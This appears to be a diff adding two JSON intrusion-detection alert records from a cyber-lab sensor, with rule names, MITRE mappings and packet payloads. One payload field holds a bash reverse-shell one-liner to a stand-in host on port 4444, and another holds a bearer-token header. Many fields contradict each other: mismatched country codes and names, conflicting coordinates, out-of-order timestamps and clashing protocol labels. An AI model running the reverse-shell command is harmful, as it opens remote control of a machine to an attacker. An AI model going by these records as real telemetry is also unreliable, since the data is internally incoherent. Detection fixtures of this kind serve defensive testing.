+      "geo": {
+        "timezone": "Europe/London",
+        "ip": "199.187.161.60",
+        "isp": "Amazon.com",
+        "latitude": 17.748,
+        "continent_code": "NA",
+        "as_org": "CLOUDFLARENET",
+        "organization": "Amazon.com",
+        "country_code2": "SG",
+        "country_name": "Germany",
+        "country_code3": "GBR",
+        "location": {
+          "lon": -67.54,
+          "lat": -3.559
+        },
+        "asn": 400152,
+        "longitude": -4.764
+      }
+    },
+    "alert_sent": "true",
+    "rule": {
+      "severity": "MEDIUM",
+      "name": "ET EXPLOIT Local privilege escalation pattern",
+      "id": 2061783,
+      "category": "Privilege Escalation"
+    },
+    "match_time": "2026-04-16T21:50:12.833297",
+    "source": {
+      "address": "192.168.24.84",
+      "port": 30940,
+      "ip": "192.168.24.84"
+    },
+    "network": {
+      "community_id": "1:cL0SAHy3QN8boHJNQZo299gRBDbs",
+      "protocol": "dns",
+      "transport": "TCP"
+    },
+    "tags": [
+      "external_destination",
+      "priority_medium",
+      "dns",
+      "http"
+    ],
+    "td": {
+      "alert": {
+        "severity": 12,
+        "indicator": "ET EXPLOIT Local privilege escalation pattern",
+        "csc": "CSC 13. Network Monitoring and Defense",
+        "solution": "Validate with administrator whether activity is authorised",
+        "name": "Server Alert - Potential persistence indicator",
+        "description": "Unexpected scheduled task or shell execution was observed",
+        "doc": {
+          "_index": "td-docs-2026.04",
+          "_id": "BDOYEM5X17awP30QZ3ge"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1059",
+            "T1053"
+          ],
+          "technique": [
+            "Application Layer Protocol",
+            "Command and Scripting Interpreter"
+          ],
+          "tactic": [
+            "Persistence",
+            "Command and Control"
+          ]
+        },
+        "source": {
+          "system": "192.168.24.84"
+        },
+        "message": "Potential backdoor telemetry seen on sensor for tenant cyberlab983",
+        "intent": "Command and Control",
+        "num_hits": 6
+      },
+      "ids": {
+        "in_iface": "ens3",
+        "community_id": "1:cL0SAHy3QN8boHJNQZo299gRBDbs",
+        "vlan": [
+          120
+        ],
+        "stream": 2,
+        "alert": {
+          "rev": 4,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET EXPLOIT Local privilege escalation pattern\"; sid:2061783; rev:5;)"
+        },
+        "flow_id": 677584990965392,
+        "payload_printable": "bash -i >& /dev/tcp/198.51.100.23/4444 0>&1",
+        "tx_id": 3,
+        "packet": "ikk0Rhd64BPf/sn07xnhd91AGWYtv3TkybBs/QQS/7FwBaUes2w+8bJzpP7nNrg5goDFrnNIgtJQ7uXxPEe0GMXC26tsJNiwpe7Khitk83XIiya64zjDfE=CVRl3X782Lv18Z4Wjg48pKpOubB2RRe/XubM5aTJxheuo1b73d7684P7mHx+vywhNZcoFmyyYsh8",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T06:15:48.652776Z",
+    "host": {
+      "name": "TD-CYBERLAB221-SENSOR-08"
+    },
+    "event": {
+      "severity": 6,
+      "ingested": "2026-04-16T09:08:21.237247Z",
+      "provider": "Network Intrusion",
+      "kind": "event",
+      "created": "2026-04-16T19:16:45.174899Z",
+      "module": "auditd",
+      "type": "info",
+      "dataset": "osquery.result"
+    },
+    "tenant": "cyberlab793",
+    "alert_info": {
+      "type": "network"
+    }
+  }
+}
+{
+  "_index": "td-alerts",
+  "_type": "_doc",
+  "_id": "6753101164144189050",
+  "_version": 1,
+  "_score": null,
+  "_source": {
+    "alert_time": "2026-04-16T15:22:00.851472Z",
+    "agent": {
+      "hostname": "TD-CYBERLAB396-SENSOR-02"
+    },
+    "source_system": "192.168.224.164",
+    "destination": {
+      "geo": {
+        "timezone": "Australia/Sydney",
+        "ip": "124.72.4.33",
+        "isp": "DigitalOcean",
+        "latitude": -54.564,
+        "continent_code": "NA",
+        "as_org": "AMAZON-02",
+        "organization": "Amazon.com",
+        "country_code2": "AU",
+        "country_name": "Germany",
+        "country_code3": "AUS",
+        "location": {
+          "lon": 29.811,
+          "lat": -42.067
+        },
+        "asn": 31803,
+        "longitude": 152.548
+      }
+    },
+    "alert_sent": "false",
+    "rule": {
+      "severity": "CRITICAL",
+      "name": "ET DNS Suspicious TXT response",
+      "id": 2050442,
+      "category": "Command and Control"
+    },
+    "match_time": "2026-04-16T15:30:59.709816",
+    "source": {
+      "address": "192.168.224.164",
+      "port": 26795,
+      "ip": "192.168.224.164"
+    },
+    "network": {
+      "community_id": "1:6rT4d6gihvCFQ/TMaor/XrSoEjDy",
+      "protocol": "ssh",
+      "transport": "TCP"
+    },
+    "tags": [
+      "internal_source",
+      "http",
+      "anomaly",
+      "ids",
+      "priority_medium"
+    ],
+    "td": {
+      "alert": {
+        "severity": 9,
+        "indicator": "ET DNS Suspicious TXT response",
+        "csc": "CSC 16. Application Software Security",
+        "solution": "Validate with administrator whether activity is authorised",
+        "name": "Server Alert - Potential persistence indicator",
+        "description": "Traffic pattern resembles post-exploitation activity",
+        "doc": {
+          "_index": "threat-docs",
+          "_id": "hB0rMgt7V1WzmWm79Zvj"
+        },
+        "mitre": {
+          "tactic_id": [
+            "T1105",
+            "T1053"
+          ],
+          "technique": [
+            "Boot or Logon Autostart Execution",
+            "Command and Scripting Interpreter"
+          ],
+          "tactic": [
+            "Defense Evasion",
+            "Command and Control"
+          ]
+        },
+        "source": {
+          "system": "192.168.224.164"
+        },
+        "message": "Persistence-related activity detected on monitored asset 192.168.224.164",
+        "intent": "Persistence",
+        "num_hits": 6
+      },
+      "ids": {
+        "in_iface": "bond0",
+        "community_id": "1:6rT4d6gihvCFQ/TMaor/XrSoEjDy",
+        "vlan": [
+          210
+        ],
+        "stream": 2,
+        "alert": {
+          "rev": 8,
+          "gid": 1,
+          "rule": "alert tcp $HOME_NET any -> any any (msg:\"ET DNS Suspicious TXT response\"; sid:2050442; rev:8;)"
+        },
+        "flow_id": 7151277567075169,
+        "payload_printable": "Authorization: Bearer zn0v5oarg5vjrkzxp5",
+        "tx_id": 1,
+        "packet": "mefnW7zbC80AIX41HfvRzkIp5U08zF+wCf1/qmNlMG8Ei7nNYiXF5dJn0wirQMEgmOpNtOxJWc+8JxUop8xKqB02IEHXovigK2YD4gAWydNmgmUffrPDBgTiKlT/OuvF2SFQ29sSncyr8iqfy1NK8nIm9s+q/UzXLpKY",
+        "packet_info": {
+          "linktype": 1
+        }
+      }
+    },
+    "@timestamp": "2026-04-16T00:49:57.107836Z",
+    "host": {
+      "name": "TD-CYBERLAB705-SENSOR-09"
+    },
+    "event": {
+      "severity": 10,
+      "ingested": "2026-04-16T15:50:00.123401Z",
+      "provider": "Network Intrusion",
+      "kind": "alert",
+      "created": "2026-04-16T07:06:34.006945Z",
+      "module": "auditd",
+      "type": "denied",
+      "dataset": "osquery.result"
+    },
+    "tenant": "cyberlab114",
+    "alert_info": {
+      "type": "network"
+    }
+  }
+}
